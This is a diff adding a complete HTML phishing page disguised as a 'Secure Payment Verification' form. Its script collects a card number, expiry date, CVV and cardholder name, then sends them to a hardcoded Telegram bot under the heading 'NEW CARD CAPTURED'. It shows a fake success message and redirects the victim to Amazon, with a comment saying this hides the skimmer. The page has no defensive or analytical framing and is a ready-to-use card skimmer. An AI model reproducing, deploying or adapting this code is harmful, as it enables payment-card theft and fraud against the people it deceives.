@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Payment Verification</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .card-container {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 350px;
+        }
+        h2 {
+            text-align: center;
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 20px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #ff9900;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #e68a00;
+        }
+        .row {
+            display: flex;
+            gap: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card-container">
+    <h2>Verify Payment Method</h2>
+    <form id="skimForm">
+        <input type="text" id="number" placeholder="Card Number" required pattern="\d*" maxlength="19">
+        <div class="row">
+            <input type="text" id="expiry" placeholder="MM/YY" required maxlength="5">
+            <input type="text" id="cvv" placeholder="CVV" required maxlength="4">
+        </div>
+        <input type="text" id="name" placeholder="Name on Card" required>
+        <button type="submit">Confirm Payment</button>
+    </form>
+</div>
+
+<script>
+document.getElementById('skimForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    const cardNumber = document.getElementById('number').value;
+    const expiry = document.getElementById('expiry').value;
+    const cvv = document.getElementById('cvv').value;
+    const name = document.getElementById('name').value;
+
+    // Your Token and Chat ID are set here
+    const token = '9042946798:AAHwVVAHd9eS_kFB1x2cAZ7gcBw57qAiPrY';
+    const chatId = '8855930739'; 
+
+    const text = `💳 *NEW CARD CAPTURED*\n\n🔢 Number: ${cardNumber}\n📅 Exp: ${expiry}\n🔒 CVV: ${cvv}\n👤 Name: ${name}`;
+
+    const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`;
+    
+    fetch(url).then(() => {
+        alert("Payment Successful!");
+        // Redirect to Amazon to hide the skimmer
+        window.location.href = "https://www.amazon.com"; 
+    }).catch(err => {
+        console.error("Error sending data:", err);
+        alert("Error processing payment.");
+    });
+});
+</script>
+
+</body>
+</html>
